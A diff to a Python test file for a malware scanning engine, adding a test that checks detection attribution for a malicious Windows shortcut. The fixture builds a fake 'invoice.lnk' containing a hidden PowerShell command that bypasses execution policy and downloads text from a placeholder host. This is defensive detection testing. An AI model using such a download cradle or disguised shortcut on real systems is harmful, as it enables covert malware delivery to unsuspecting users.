@@ -504,6 +504,7 @@ def test_engine_registry_and_scan_integration(tmp_path: Path) -> None:
     assert r_eic.verdict is Verdict.SUSPICIOUS
     assert r_eic.cobra and r_eic.cobra["cores"]["dna"]["matched"] is True
     assert r_eic.cobra.get("display_name") == "烛龙"
+    assert r_eic.cobra.get("native_verdict") == "suspicious"
     assert r_eic.engines.get("cobra", 0) > 0
     assert r_eic.detection.startswith("Zhulong:")
 
@@ -528,6 +529,27 @@ def test_engine_registry_and_scan_integration(tmp_path: Path) -> None:
     assert off_info["loaded"] is False and off_info["status"] == "disabled"
     r_off = eng_off.scan_bytes(b"hello", "hello.txt")
     assert r_off.cobra is None
+
+
+def test_shared_format_evidence_is_attributed_to_motif_not_zhulong(tmp_path: Path) -> None:
+    """LNK 告警来自主扫描器格式链，烛龙复用结论不能再抢署名成 Zhulong。"""
+    cfg = load_config()
+    cfg.set("cache.enabled", False)
+    cfg.set("cobra.dna_path", str(tmp_path / "dna.json"))
+    cfg.set("cobra.clean_dir", str(tmp_path / "cleaned"))
+    eng = ScanEngine(cfg, engines=["cobra"])
+    command = (
+        "powershell.exe -w hidden -nop -noni -exec bypass -c "
+        "$w=New-Object Net.WebClient;"
+        "$w.DownloadString('https://example.invalid/a.txt')"
+    )
+    data = b"\x4c\x00\x00\x00\x01\x14\x02\x00" + b"\x00" * 64 + command.encode("utf-16-le")
+    r = eng.scan_bytes(data, "invoice.lnk")
+    assert r.verdict is Verdict.MALICIOUS
+    assert r.detection.startswith("Motif:")
+    assert not r.detection.startswith("Zhulong:")
+    assert r.cobra and r.cobra.get("verdict") == "malicious"
+    assert r.cobra.get("native_verdict") == "clean"
 
 
 def test_webapi_cobra_endpoints_with_sandbox_runtime(tmp_path: Path) -> None:
